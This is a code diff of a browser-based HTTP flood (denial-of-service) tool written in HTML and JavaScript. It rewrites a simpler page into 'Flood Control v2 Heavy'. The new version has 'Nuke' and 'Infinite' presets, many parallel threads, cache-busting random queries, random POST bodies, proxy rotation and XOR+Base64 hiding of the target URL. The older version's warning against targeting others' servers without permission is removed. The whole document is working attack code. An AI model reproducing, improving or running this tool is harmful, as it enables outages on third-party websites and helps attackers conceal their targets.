@@ -1,326 +1,649 @@
 <!DOCTYPE html>
 <html lang="ja">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>KNT</title>
-<style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body {
-    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
-    background: #14171c;
-    color: #e5e7eb;
-    min-height: 100vh;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    padding: 16px;
-  }
-  .panel {
-    width: 100%;
-    max-width: 680px;
-    background: #1c2026;
-    border: 1px solid #2c313a;
-    border-radius: 12px;
-    padding: 24px;
-    box-shadow: 0 16px 40px rgba(0, 0, 0, 0.45);
-  }
-  .header {
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    gap: 10px;
-    margin-bottom: 20px;
-  }
-  .badge {
-    width: 34px;
-    height: 34px;
-    border-radius: 999px;
-    background: #2b313b;
-    border: 1px solid #454d59;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    font-size: 12px;
-    font-weight: 700;
-    color: #f3f4f6;
-  }
-  h1 {
-    font-size: 20px;
-    font-weight: 700;
-    letter-spacing: 0.08em;
-    color: #f9fafb;
-  }
-  .field {
-    margin-bottom: 14px;
-  }
-  label {
-    display: block;
-    font-size: 13px;
-    font-weight: 600;
-    color: #6ee7b7;
-    margin-bottom: 6px;
-  }
-  input, select {
-    width: 100%;
-    background: #0d0f12;
-    border: 1px solid #2d333b;
-    border-radius: 6px;
-    padding: 11px 12px;
-    color: #e5e7eb;
-    font-size: 14px;
-    outline: none;
-  }
-  input:focus, select:focus {
-    border-color: #6ee7b7;
-  }
-  .btn-row {
-    display: grid;
-    grid-template-columns: 1fr 1fr;
-    gap: 10px;
-    margin-top: 18px;
-  }
-  button {
-    border: 1px solid #4b5563;
-    border-radius: 6px;
-    padding: 12px;
-    font-size: 15px;
-    font-weight: 700;
-    cursor: pointer;
-    transition: 0.15s;
-  }
-  .fire {
-    background: #374151;
-    color: #fbbf24;
-  }
-  .fire:hover:not(:disabled) {
-    background: #4b5563;
-  }
-  .stop {
-    background: #262c36;
-    color: #e5e7eb;
-  }
-  .stop:hover:not(:disabled) {
-    background: #374151;
-  }
-  button:disabled {
-    opacity: 0.45;
-    cursor: not-allowed;
-  }
-  .note {
-    font-size: 11px;
-    color: #9ca3af;
-    text-align: right;
-    margin-top: 10px;
-  }
-  .stats {
-    display: grid;
-    grid-template-columns: repeat(4, 1fr);
-    gap: 8px;
-    margin-top: 12px;
-  }
-  .stat {
-    background: #0d0f12;
-    border: 1px solid #262b33;
-    border-radius: 6px;
-    padding: 8px 6px;
-    text-align: center;
-  }
-  .stat .num {
-    font-size: 15px;
-    font-weight: 700;
-    color: #f3f4f6;
-  }
-  .stat .lbl {
-    font-size: 10px;
-    color: #9ca3af;
-  }
-  .log-wrap {
-    margin-top: 12px;
-  }
-  .log-title {
-    font-size: 12px;
-    font-weight: 700;
-    color: #6ee7b7;
-    margin-bottom: 6px;
-  }
-  .log {
-    background: #0d0f12;
-    border: 1px solid #2d333b;
-    border-radius: 6px;
-    height: 170px;
-    overflow-y: auto;
-    padding: 10px;
-    font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
-    font-size: 12px;
-    color: #9ca3af;
-    line-height: 1.5;
-  }
-  .ok { color: #34d399; }
-  .err { color: #f87171; }
-  .info { color: #60a5fa; }
-</style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Flood Control v2 Heavy + DROP PANEL (∞)</title>
+  <style>
+    :root {
+      --bg: #0a0c10;
+      --card: #12151c;
+      --border: #2a303c;
+      --text: #e8eaed;
+      --muted: #8b949e;
+      --accent: #cf222e;
+      --accent-hover: #e5534b;
+      --green: #238636;
+      --input-bg: #0d1117;
+      --focus: #f85149;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Helvetica, Arial, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.5;
+      padding: 20px;
+      min-height: 100vh;
+    }
+    h1 { font-size: 1.4rem; font-weight: 700; margin-bottom: 2px; letter-spacing: -0.03em; }
+    .subtitle { color: var(--muted); font-size: 0.8rem; margin-bottom: 22px; }
+    .grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 16px;
+      max-width: 1200px;
+    }
+    @media (max-width: 860px) { .grid { grid-template-columns: 1fr; } }
+    .card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 16px 18px;
+    }
+    .card.full { grid-column: 1 / -1; }
+    .card h2 {
+      font-size: 0.7rem;
+      text-transform: uppercase;
+      letter-spacing: 0.07em;
+      color: var(--muted);
+      margin-bottom: 12px;
+      font-weight: 600;
+    }
+    label { display: block; font-size: 0.78rem; color: var(--muted); margin-bottom: 5px; }
+    input[type="text"], input[type="number"], select, textarea {
+      width: 100%;
+      background: var(--input-bg);
+      border: 1px solid var(--border);
+      border-radius: 7px;
+      color: var(--text);
+      padding: 9px 11px;
+      font-size: 0.88rem;
+      font-family: inherit;
+      outline: none;
+      transition: border-color 0.12s;
+    }
+    input:focus, select:focus, textarea:focus { border-color: var(--focus); }
+    textarea {
+      min-height: 90px;
+      resize: vertical;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 0.78rem;
+    }
+    .row { display: flex; gap: 10px; margin-bottom: 12px; align-items: flex-end; }
+    .row > * { flex: 1; }
+    .checkbox-row {
+      display: flex; align-items: center; gap: 8px;
+      margin-bottom: 10px; font-size: 0.84rem;
+    }
+    .checkbox-row input { width: auto; }
+    .btn-row { display: flex; gap: 10px; margin-top: 12px; flex-wrap: wrap; }
+    button {
+      border: none;
+      border-radius: 7px;
+      padding: 10px 18px;
+      font-size: 0.88rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.12s, opacity 0.12s;
+    }
+    button:disabled { opacity: 0.45; cursor: not-allowed; }
+    .btn-start { background: var(--accent); color: #fff; }
+    .btn-start:hover:not(:disabled) { background: var(--accent-hover); }
+    .btn-stop { background: #30363d; color: var(--text); }
+    .btn-stop:hover:not(:disabled) { background: #484f58; }
+    .btn-ghost {
+      background: transparent;
+      border: 1px solid var(--border);
+      color: var(--muted);
+      padding: 7px 12px;
+      font-size: 0.78rem;
+    }
+    .btn-ghost:hover { border-color: var(--muted); color: var(--text); }
+    .presets { display: flex; gap: 8px; margin-bottom: 14px; flex-wrap: wrap; }
+    .presets button {
+      background: #21262d;
+      color: var(--text);
+      padding: 6px 12px;
+      font-size: 0.75rem;
+    }
+    .presets button:hover { background: #30363d; }
+    .stats {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(110px, 1fr));
+      gap: 10px;
+    }
+    .stat {
+      background: var(--input-bg);
+      border: 1px solid var(--border);
+      border-radius: 7px;
+      padding: 10px 12px;
+    }
+    .stat .label { font-size: 0.68rem; color: var(--muted); text-transform: uppercase; letter-spacing: 0.04em; }
+    .stat .value { font-size: 1.1rem; font-weight: 600; margin-top: 2px; }
+    .status-badge {
+      display: inline-block;
+      padding: 3px 8px;
+      border-radius: 4px;
+      font-size: 0.72rem;
+      font-weight: 700;
+      letter-spacing: 0.04em;
+    }
+    .status-idle { background: #30363d; color: var(--muted); }
+    .status-running { background: var(--green); color: #fff; }
+    .status-stopped { background: #6e7681; color: #fff; }
+    .log {
+      background: var(--input-bg);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      height: 170px;
+      overflow-y: auto;
+      padding: 10px 12px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 0.75rem;
+      color: var(--muted);
+      line-height: 1.5;
+    }
+    .log div { margin-bottom: 2px; }
+    .ok { color: #57F287; }
+    .err { color: #ff4d4d; }
+    .info { color: #5865F2; }
+    .note {
+      font-size: 0.72rem;
+      color: var(--muted);
+      margin-top: 10px;
+      line-height: 1.55;
+    }
+  </style>
 </head>
 <body>
-  <div class="panel">
-    <div class="header">
-      <div class="badge">KNT</div>
-      <h1>KNT</h1>
+  <h1>Flood Control v2 Heavy</h1>
+  <p class="subtitle">3-in-1 (Heavy + DROP PANEL + v2) · Infinite (∞) ready · PROXY + ENCRYPT</p>
+
+  <div class="grid">
+    <!-- TARGET -->
+    <div class="card">
+      <h2>Target</h2>
+      <label for="target">Target URL / IP (plain or encrypted)</label>
+      <input type="text" id="target" placeholder="https://example.com/ or encrypted string">
+      <div class="checkbox-row" style="margin-top:10px">
+        <input type="checkbox" id="targetEncrypted">
+        <label for="targetEncrypted" style="margin:0">Target is encrypted (Base64 + XOR)</label>
+      </div>
+      <div class="btn-row">
+        <button class="btn-ghost" id="btnEncrypt">現在のTargetを暗号化して表示</button>
+        <button class="btn-ghost" id="btnDecrypt">暗号化Targetを復号して表示</button>
+      </div>
+      <p class="note">・Target暗号化: XOR + Base64。キーはページ内固定（簡易隠蔽用）</p>
     </div>
 
-    <div class="field">
-      <label for="target">URL</label>
-      <input type="text" id="target" placeholder="https://...">
+    <!-- PROXY -->
+    <div class="card">
+      <h2>Proxy / IP Rotation</h2>
+      <label for="proxyList">Proxy list (one per line) — http://user:pass@ip:port or ip:port</label>
+      <textarea id="proxyList" placeholder="http://user:pass@1.2.3.4:8080&#10;5.6.7.8:3128"></textarea>
+      <div class="checkbox-row" style="margin-top:10px">
+        <input type="checkbox" id="rotateProxy" checked>
+        <label for="rotateProxy" style="margin:0">リクエストごとにProxyをローテーション</label>
+      </div>
+      <p class="note">
+        ブラウザのfetchは任意Proxyを直接指定できない制限がある。<br>
+        ここは「Proxyリストを保持してローテーション管理」するUI。
+      </p>
     </div>
 
-    <div class="field">
-      <label for="method">メソッド</label>
-      <select id="method">
-        <option value="MIX" selected>MIX</option>
-        <option value="GET">GET</option>
-        <option value="POST">POST</option>
-        <option value="HEAD">HEAD</option>
-      </select>
+    <!-- FLOOD SETTINGS -->
+    <div class="card">
+      <h2>Flood Settings</h2>
+      <div class="presets">
+        <button type="button" data-preset="light">Light</button>
+        <button type="button" data-preset="medium">Medium</button>
+        <button type="button" data-preset="heavy">Heavy</button>
+        <button type="button" data-preset="nuke">Nuke</button>
+        <button type="button" data-preset="infinite">Infinite (∞)</button>
+      </div>
+      <div class="row">
+        <div>
+          <label for="method">Method</label>
+          <select id="method">
+            <option value="GET">HTTP GET</option>
+            <option value="POST">HTTP POST</option>
+            <option value="HEAD">HTTP HEAD</option>
+            <option value="MIXED" selected>Mixed</option>
+          </select>
+        </div>
+      </div>
+      <div class="row">
+        <div>
+          <label for="threads">Threads</label>
+          <input type="number" id="threads" value="80" min="1" max="500">
+        </div>
+        <div>
+          <label for="reqsPerThread">Reqs / Thread (0 = ∞)</label>
+          <input type="number" id="reqsPerThread" value="0" min="0" step="1">
+        </div>
+        <div>
+          <label for="delay">Delay (ms)</label>
+          <input type="number" id="delay" value="0" min="0" max="10000">
+        </div>
+      </div>
+      <div class="row">
+        <div>
+          <label for="burst">Burst size (parallel per tick)</label>
+          <input type="number" id="burst" value="8" min="1" max="50">
+        </div>
+        <div>
+          <label for="timeout">Timeout (ms)</label>
+          <input type="number" id="timeout" value="3000" min="500" max="30000">
+        </div>
+      </div>
+      <div class="checkbox-row">
+        <input type="checkbox" id="infiniteReqs" checked>
+        <label for="infiniteReqs" style="margin:0">無限ループ（STOPを押すまで継続）</label>
+      </div>
+      <div class="checkbox-row">
+        <input type="checkbox" id="keepAlive" checked>
+        <label for="keepAlive" style="margin:0">Keep-Alive / connection reuse attempt</label>
+      </div>
+      <div class="checkbox-row">
+        <input type="checkbox" id="randomPath" checked>
+        <label for="randomPath" style="margin:0">Append random query string (cache bust)</label>
+      </div>
+      <div class="checkbox-row">
+        <input type="checkbox" id="postPayload" checked>
+        <label for="postPayload" style="margin:0">Attach random POST payload (DROP PANEL style)</label>
+      </div>
+      <div class="btn-row">
+        <button class="btn-start" id="btnStart">START DROP</button>
+        <button class="btn-stop" id="btnStop" disabled>STOP</button>
+        <button class="btn-ghost" id="btnClearLog">Clear Log</button>
+      </div>
     </div>
 
-    <div class="field">
-      <label for="threads">並行処理数</label>
-      <input type="number" id="threads" value="25" min="1" max="200">
+    <!-- STATUS -->
+    <div class="card">
+      <h2>Status</h2>
+      <div class="stats">
+        <div class="stat">
+          <div class="label">Status</div>
+          <div class="value" id="statStatus"><span class="status-badge status-idle">IDLE</span></div>
+        </div>
+        <div class="stat">
+          <div class="label">Sent</div>
+          <div class="value" id="statSent">0</div>
+        </div>
+        <div class="stat">
+          <div class="label">OK</div>
+          <div class="value" id="statSuccess">0</div>
+        </div>
+        <div class="stat">
+          <div class="label">Fail</div>
+          <div class="value" id="statFailed">0</div>
+        </div>
+        <div class="stat">
+          <div class="label">Current Proxy</div>
+          <div class="value" id="statProxy" style="font-size:0.8rem">—</div>
+        </div>
+        <div class="stat">
+          <div class="label">Elapsed</div>
+          <div class="value" id="statElapsed">0s</div>
+        </div>
+        <div class="stat">
+          <div class="label">Rate</div>
+          <div class="value" id="statRate">0 req/s</div>
+        </div>
+        <div class="stat">
+          <div class="label">Peak Rate</div>
+          <div class="value" id="statPeak">0 req/s</div>
+        </div>
+      </div>
+      <p class="note">
+        ・IP変更: ブラウザ単体では任意Proxy指定不可。OSのProxy / VPN / 外部ツールが必要<br>
+        ・Reqs / Thread を 0 にするか「無限ループ」ON で終了なし
+      </p>
     </div>
 
-    <div class="field">
-      <label for="reqs">回数</label>
-      <input type="number" id="reqs" value="1000" min="1" max="5000">
-    </div>
-
-    <div class="field">
-      <label for="delay">間隔 (ms)</label>
-      <input type="number" id="delay" value="50" min="0" max="5000">
-    </div>
-
-    <div class="btn-row">
-      <button class="fire" id="startBtn" onclick="startDrop()">発射</button>
-      <button class="stop" id="stopBtn" onclick="stopDrop()" disabled>ストップ</button>
-    </div>
-
-    <p class="note">許可なく他人のサーバーに送信しないでください。検証は管理下・許可済みの環境のみで自己責任で行ってください。</p>
-
-    <div class="stats">
-      <div class="stat"><div class="num" id="sent">0</div><div class="lbl">送信数</div></div>
-      <div class="stat"><div class="num" id="ok">0</div><div class="lbl">完了</div></div>
-      <div class="stat"><div class="num" id="fail">0</div><div class="lbl">失敗</div></div>
-      <div class="stat"><div class="num" id="rate">0</div><div class="lbl">REQ/s</div></div>
-    </div>
-
-    <div class="log-wrap">
-      <div class="log-title">log</div>
-      <div class="log" id="log"><div>待機中</div></div>
+    <!-- LOG -->
+    <div class="card full">
+      <h2>Activity Log</h2>
+      <div class="log" id="log"></div>
     </div>
   </div>
 
-<script>
-let running = false;
-let controllers = [];
-let sent = 0, ok = 0, fail = 0;
-let startTime = 0;
-let rateTimer = null;
+  <script>
+    const XOR_KEY = "FloodCtrl_v2_Key_9x7k";
+    const METHODS = ["GET", "POST", "HEAD"];
 
-const methods = ['GET', 'POST', 'HEAD'];
-
-function log(msg, cls = '') {
-  const el = document.getElementById('log');
-  const d = document.createElement('div');
-  if (cls) d.className = cls;
-  d.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
-  el.appendChild(d);
-  el.scrollTop = el.scrollHeight;
-}
-
-function updateStats() {
-  document.getElementById('sent').textContent = sent;
-  document.getElementById('ok').textContent = ok;
-  document.getElementById('fail').textContent = fail;
-  const elapsed = (Date.now() - startTime) / 1000;
-  document.getElementById('rate').textContent = elapsed > 0 ? Math.round(sent / elapsed) : 0;
-}
-
-async function flood(target, method, count, delay) {
-  for (let i = 0; i < count && running; i++) {
-    const m = method === 'MIX' ? methods[Math.floor(Math.random() * methods.length)] : method;
-    let url = target;
-    if (Math.random() > 0.5) {
-      url += (url.includes('?') ? '&' : '?') + 'r=' + Math.random().toString(36).slice(2);
+    function xorBytes(data, key) {
+      const out = new Uint8Array(data.length);
+      for (let i = 0; i < data.length; i++) {
+        out[i] = data[i] ^ key.charCodeAt(i % key.length);
+      }
+      return out;
     }
 
-    const ctrl = new AbortController();
-    controllers.push(ctrl);
+    function encryptTarget(plain) {
+      const bytes = new TextEncoder().encode(plain);
+      const xored = xorBytes(bytes, XOR_KEY);
+      let binary = "";
+      for (let i = 0; i < xored.length; i++) binary += String.fromCharCode(xored[i]);
+      return btoa(binary);
+    }
 
-    try {
+    function decryptTarget(encrypted) {
+      try {
+        const binary = atob(encrypted);
+        const bytes = new Uint8Array(binary.length);
+        for (let i = 0; i < binary.length; i++) bytes[i] = binary.charCodeAt(i);
+        const xored = xorBytes(bytes, XOR_KEY);
+        return new TextDecoder().decode(xored);
+      } catch (e) {
+        return null;
+      }
+    }
+
+    const $ = id => document.getElementById(id);
+    const targetInput = $("target");
+    const targetEncrypted = $("targetEncrypted");
+    const proxyList = $("proxyList");
+    const rotateProxy = $("rotateProxy");
+    const methodSel = $("method");
+    const threadsInput = $("threads");
+    const reqsInput = $("reqsPerThread");
+    const delayInput = $("delay");
+    const burstInput = $("burst");
+    const timeoutInput = $("timeout");
+    const infiniteReqs = $("infiniteReqs");
+    const keepAlive = $("keepAlive");
+    const randomPath = $("randomPath");
+    const postPayload = $("postPayload");
+    const btnStart = $("btnStart");
+    const btnStop = $("btnStop");
+    const btnEncrypt = $("btnEncrypt");
+    const btnDecrypt = $("btnDecrypt");
+    const btnClearLog = $("btnClearLog");
+    const logEl = $("log");
+
+    let running = false;
+    let abortControllers = [];
+    let proxies = [];
+    let proxyIndex = 0;
+    let sent = 0, success = 0, failed = 0;
+    let startTime = 0;
+    let peakRate = 0;
+    let elapsedTimer = null;
+    let lastSent = 0;
+    let lastTick = 0;
+
+    function logMsg(msg, cls = "") {
+      const d = document.createElement("div");
+      if (cls) d.className = cls;
+      d.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
+      logEl.appendChild(d);
+      while (logEl.children.length > 200) {
+        logEl.removeChild(logEl.firstChild);
+      }
+      logEl.scrollTop = logEl.scrollHeight;
+    }
+
+    const PRESETS = {
+      light:    { threads: 10,  reqs: 100,  delay: 20, burst: 2,  timeout: 5000, inf: false },
+      medium:   { threads: 30,  reqs: 300,  delay: 5,  burst: 4,  timeout: 4000, inf: false },
+      heavy:    { threads: 80,  reqs: 800,  delay: 0,  burst: 10, timeout: 3000, inf: false },
+      nuke:     { threads: 200, reqs: 2000, delay: 0,  burst: 20, timeout: 2000, inf: false },
+      infinite: { threads: 80,  reqs: 0,    delay: 0,  burst: 10, timeout: 3000, inf: true }
+    };
+
+    document.querySelectorAll("[data-preset]").forEach(btn => {
+      btn.addEventListener("click", () => {
+        const p = PRESETS[btn.dataset.preset];
+        if (!p) return;
+        threadsInput.value = p.threads;
+        reqsInput.value = p.reqs;
+        delayInput.value = p.delay;
+        burstInput.value = p.burst;
+        timeoutInput.value = p.timeout;
+        infiniteReqs.checked = p.inf;
+        logMsg(`Preset applied: ${btn.dataset.preset.toUpperCase()}`, "info");
+      });
+    });
+
+    reqsInput.addEventListener("input", () => {
+      const v = parseInt(reqsInput.value, 10);
+      if (v === 0) infiniteReqs.checked = true;
+    });
+
+    function getResolvedTarget() {
+      const raw = targetInput.value.trim();
+      if (!raw) {
+        logMsg("Target empty", "err");
+        return null;
+      }
+      let url = raw;
+      if (targetEncrypted.checked) {
+        const plain = decryptTarget(raw);
+        if (!plain) {
+          logMsg("Decrypt failed: invalid encrypted target", "err");
+          alert("復号に失敗しました。暗号化文字列とキーを確認してください。");
+          return null;
+        }
+        url = plain.trim();
+      }
+      if (!url.startsWith("http://") && !url.startsWith("https://")) {
+        logMsg("URL must start with http:// or https://", "err");
+        return null;
+      }
+      return url;
+    }
+
+    function parseProxies() {
+      return proxyList.value
+        .split("\n")
+        .map(l => l.trim())
+        .filter(l => l.length > 0);
+    }
+
+    function nextProxy() {
+      if (proxies.length === 0) return "—";
+      const p = proxies[proxyIndex % proxies.length];
+      if (rotateProxy.checked) proxyIndex++;
+      return p;
+    }
+
+    function updateStats() {
+      $("statSent").textContent = sent.toLocaleString();
+      $("statSuccess").textContent = success.toLocaleString();
+      $("statFailed").textContent = failed.toLocaleString();
+
+      const now = Date.now();
+      const elapsed = startTime ? (now - startTime) / 1000 : 0;
+      $("statElapsed").textContent = elapsed.toFixed(1) + "s";
+
+      if (lastTick > 0) {
+        const dt = (now - lastTick) / 1000;
+        if (dt > 0) {
+          const inst = (sent - lastSent) / dt;
+          if (inst > peakRate) peakRate = inst;
+        }
+      }
+      lastSent = sent;
+      lastTick = now;
+
+      const avgRate = elapsed > 0 ? (sent / elapsed) : 0;
+      $("statRate").textContent = avgRate.toFixed(1) + " req/s";
+      $("statPeak").textContent = peakRate.toFixed(1) + " req/s";
+    }
+
+    function setStatus(state) {
+      const el = $("statStatus");
+      if (state === "running") {
+        el.innerHTML = '<span class="status-badge status-running">RUNNING</span>';
+      } else if (state === "stopped") {
+        el.innerHTML = '<span class="status-badge status-stopped">STOPPED</span>';
+      } else {
+        el.innerHTML = '<span class="status-badge status-idle">IDLE</span>';
+      }
+    }
+
+    btnEncrypt.addEventListener("click", () => {
+      const plain = targetInput.value.trim();
+      if (!plain) return;
+      targetInput.value = encryptTarget(plain);
+      targetEncrypted.checked = true;
+      logMsg("Target encrypted (XOR + Base64)", "info");
+    });
+
+    btnDecrypt.addEventListener("click", () => {
+      const enc = targetInput.value.trim();
+      if (!enc) return;
+      const plain = decryptTarget(enc);
+      if (plain === null) {
+        logMsg("Decrypt failed", "err");
+        alert("復号失敗");
+        return;
+      }
+      targetInput.value = plain;
+      targetEncrypted.checked = false;
+      logMsg("Target decrypted", "info");
+    });
+
+    btnClearLog.addEventListener("click", () => {
+      logEl.innerHTML = "";
+      logMsg("Cleared.", "info");
+    });
+
+    async function fireOne(baseUrl, method, timeoutMs, controller) {
+      const currentProxy = nextProxy();
+      $("statProxy").textContent = currentProxy;
+
+      let url = baseUrl;
+      if (randomPath.checked && Math.random() > 0.35) {
+        url += (url.includes("?") ? "&" : "?") + "r=" + Math.random().toString(36).slice(2) + Date.now().toString(36);
+      }
+
+      const m = method === "MIXED"
+        ? METHODS[Math.floor(Math.random() * METHODS.length)]
+        : method;
+
+      const timeoutCtrl = new AbortController();
+      const timer = setTimeout(() => timeoutCtrl.abort(), timeoutMs);
+      const combined = new AbortController();
+      const onAbort = () => combined.abort();
+      controller.signal.addEventListener("abort", onAbort, { once: true });
+      timeoutCtrl.signal.addEventListener("abort", onAbort, { once: true });
+
       const opts = {
         method: m,
-        mode: 'no-cors',
-        cache: 'no-store',
-        signal: ctrl.signal
+        signal: combined.signal,
+        mode: "no-cors",
+        cache: "no-store",
+        credentials: "omit",
+        keepalive: keepAlive.checked
       };
-      if (m === 'POST') {
-        opts.body = 'x=' + Math.random().toString(36).repeat(20);
-        opts.headers = { 'Content-Type': 'application/x-www-form-urlencoded' };
+      if (m === "POST" && postPayload.checked) {
+        opts.body = "x=" + Math.random().toString(36).repeat(20);
+        opts.headers = { "Content-Type": "application/x-www-form-urlencoded" };
       }
-      await fetch(url, opts);
-      ok++;
-    } catch (e) {
-      if (e.name !== 'AbortError') fail++;
+
+      sent++;
+      try {
+        await fetch(url, opts);
+        success++;
+      } catch (e) {
+        if (e.name !== "AbortError") failed++;
+      } finally {
+        clearTimeout(timer);
+        controller.signal.removeEventListener("abort", onAbort);
+        timeoutCtrl.signal.removeEventListener("abort", onAbort);
+      }
     }
-    sent++;
-    if (i % 10 === 0) updateStats();
-    if (delay > 0) await new Promise(r => setTimeout(r, delay));
-  }
-}
 
-function startDrop() {
-  const target = document.getElementById('target').value.trim();
-  if (!target) {
-    log('URLを入力してください', 'err');
-    return;
-  }
-  if (!target.startsWith('http://') && !target.startsWith('https://')) {
-    log('URLは http:// または https:// から始めてください', 'err');
-    return;
-  }
+    async function worker(baseUrl, method, count, isInfinite, delayMs, burst, timeoutMs, controller) {
+      let done = 0;
+      while (running && (isInfinite || done < count)) {
+        const batch = isInfinite ? burst : Math.min(burst, count - done);
+        const promises = [];
+        for (let i = 0; i < batch; i++) {
+          promises.push(fireOne(baseUrl, method, timeoutMs, controller));
+        }
+        await Promise.allSettled(promises);
+        done += batch;
+        if (delayMs > 0 && running) {
+          await new Promise(r => setTimeout(r, delayMs));
+        }
+      }
+    }
 
-  running = true;
-  sent = ok = fail = 0;
-  startTime = Date.now();
-  controllers = [];
-  document.getElementById('startBtn').disabled = true;
-  document.getElementById('stopBtn').disabled = false;
-  document.getElementById('log').innerHTML = '';
+    async function startDrop() {
+      const url = getResolvedTarget();
+      if (!url) return;
 
-  const method = document.getElementById('method').value;
-  const threads = parseInt(document.getElementById('threads').value, 10) || 25;
-  const reqs = parseInt(document.getElementById('reqs').value, 10) || 1000;
-  const delay = parseInt(document.getElementById('delay').value, 10) || 0;
+      const threads = Math.max(1, parseInt(threadsInput.value, 10) || 80);
+      const rawReqs = parseInt(reqsInput.value, 10);
+      const reqs = Number.isNaN(rawReqs) ? 0 : Math.max(0, rawReqs);
+      const isInfinite = infiniteReqs.checked || reqs === 0;
+      const delay = Math.max(0, parseInt(delayInput.value, 10) || 0);
+      const burst = Math.max(1, parseInt(burstInput.value, 10) || 8);
+      const timeoutMs = Math.max(500, parseInt(timeoutInput.value, 10) || 3000);
+      const method = methodSel.value;
 
-  log(`開始 → ${target}`, 'info');
-  log(`Method:${method} 並行:${threads} 回数:${reqs} 間隔:${delay}ms`, 'info');
+      proxies = parseProxies();
+      proxyIndex = 0;
+      sent = success = failed = 0;
+      peakRate = 0;
+      lastSent = 0;
+      lastTick = 0;
+      running = true;
+      startTime = Date.now();
+      abortControllers = [];
 
-  rateTimer = setInterval(updateStats, 500);
+      btnStart.disabled = true;
+      btnStop.disabled = false;
+      logEl.innerHTML = "";
+      setStatus("running");
+      updateStats();
 
-  for (let t = 0; t < threads; t++) {
-    flood(target, method, reqs, delay);
-  }
-}
+      const reqLabel = isInfinite ? "∞" : String(reqs);
+      logMsg(`DROP started -> ${url}`, "info");
+      logMsg(`Method:${method} Threads:${threads} Req/Thread:${reqLabel} Burst:${burst} Delay:${delay}ms`, "info");
 
-function stopDrop() {
-  running = false;
-  controllers.forEach(c => c.abort());
-  controllers = [];
-  clearInterval(rateTimer);
-  document.getElementById('startBtn').disabled = false;
-  document.getElementById('stopBtn').disabled = true;
-  updateStats();
-  log('ストップしました', 'err');
-}
-</script>
+      clearInterval(elapsedTimer);
+      elapsedTimer = setInterval(updateStats, 300);
+
+      const workers = [];
+      for (let t = 0; t < threads; t++) {
+        const controller = new AbortController();
+        abortControllers.push(controller);
+        workers.push(worker(url, method, reqs, isInfinite, delay, burst, timeoutMs, controller));
+      }
+
+      await Promise.allSettled(workers);
+
+      if (running) {
+        running = false;
+        btnStart.disabled = false;
+        btnStop.disabled = true;
+        setStatus("stopped");
+        clearInterval(elapsedTimer);
+        updateStats();
+        logMsg(`DONE -> sent=${sent} ok=${success} fail=${failed}`, "ok");
+      }
+    }
+
+    function stopDrop() {
+      running = false;
+      abortControllers.forEach(c => c.abort());
+      abortControllers = [];
+      clearInterval(elapsedTimer);
+      btnStart.disabled = false;
+      btnStop.disabled = true;
+      setStatus("stopped");
+      updateStats();
+      logMsg("STOPPED", "err");
+    }
+
+    btnStart.addEventListener("click", startDrop);
+    btnStop.addEventListener("click", stopDrop);
+  </script>
 </body>
 </html>
